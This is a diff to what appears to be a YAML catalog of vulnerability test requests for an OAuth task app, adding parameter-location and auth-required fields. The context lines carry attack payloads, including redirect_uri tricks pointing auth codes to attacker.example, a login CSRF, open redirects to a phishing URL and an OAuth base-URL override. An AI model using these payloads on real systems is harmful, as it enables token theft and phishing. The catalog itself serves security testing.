@@ -42,6 +42,8 @@ vulnerabilities:
     endpoint: /authorize
     method: GET
     param: redirect_uri
+    location: query
+    auth_required: true
     request: |
       GET /authorize?client_id=task-app&response_type=code&scope=name%20email&prompt=none&state=s1&redirect_uri=http://attacker.example%23.localhost/oauth/x HTTP/1.1
       Host: {{Hostname}}
@@ -58,6 +60,8 @@ vulnerabilities:
     endpoint: /token
     method: POST
     param: redirect_uri
+    location: body
+    auth_required: false
     request: |
       POST /token HTTP/1.1
       Host: {{Hostname}}
@@ -78,6 +82,8 @@ vulnerabilities:
     endpoint: /api/tasks
     method: GET
     param: task_auth_token
+    location: cookie
+    auth_required: false
     request: |
       GET /api/tasks HTTP/1.1
       Host: {{Hostname}}
@@ -96,6 +102,8 @@ vulnerabilities:
     endpoint: /oauth/login
     method: GET
     param: state
+    location: query
+    auth_required: false
     request: |
       GET /oauth/login?code={{attacker_code}}&state=YXR0YWNrZXI= HTTP/1.1
       Host: {{Hostname}}
@@ -112,6 +120,8 @@ vulnerabilities:
     endpoint: /api/config/oauth
     method: POST
     param: oauthBaseUrl
+    location: body
+    auth_required: false
     request: |
       POST /api/config/oauth HTTP/1.1
       Host: {{Hostname}}
@@ -130,6 +140,8 @@ vulnerabilities:
     endpoint: /logout
     method: GET
     param: returnTo
+    location: query
+    auth_required: false
     request: |
       GET /logout?returnTo=https://attacker.example/phish HTTP/1.1
       Host: {{Hostname}}
@@ -144,6 +156,8 @@ vulnerabilities:
     endpoint: /login
     method: POST
     param: returnTo
+    location: body
+    auth_required: true
     request: |
       POST /login HTTP/1.1
       Host: {{Hostname}}
@@ -160,6 +174,7 @@ vulnerabilities:
       X-Frame-Options, so the consent page can be framed for clickjacking.
     endpoint: /authorize
     method: GET
+    auth_required: false
     request: |
       GET /authorize HTTP/1.1
       Host: {{Hostname}}
